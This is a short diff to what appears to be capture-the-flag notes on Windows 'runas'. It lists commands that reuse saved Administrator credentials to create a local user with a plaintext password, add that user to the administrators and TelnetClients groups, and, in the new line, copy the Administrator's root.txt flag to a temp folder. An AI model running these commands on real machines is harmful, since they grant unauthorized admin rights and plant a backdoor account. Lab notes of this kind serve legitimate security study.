@@ -14,3 +14,4 @@ Runas
 * `runas /user:ACCESS\Administrator /savecred "net user /add manolo Caca123"`
 * `runas /user:ACCESS\Administrator /savecred "net localgroup administrators manolo /add"`
 * `runas /user:ACCESS\Administrator /savecred "net localgroup TelnetClients manolo /add"`
+* `runas /user:ACCESS\Administrator /savecred "cmd /c type C:\Users\Administrator\Desktop\root.txt > C:\temp\caca"`
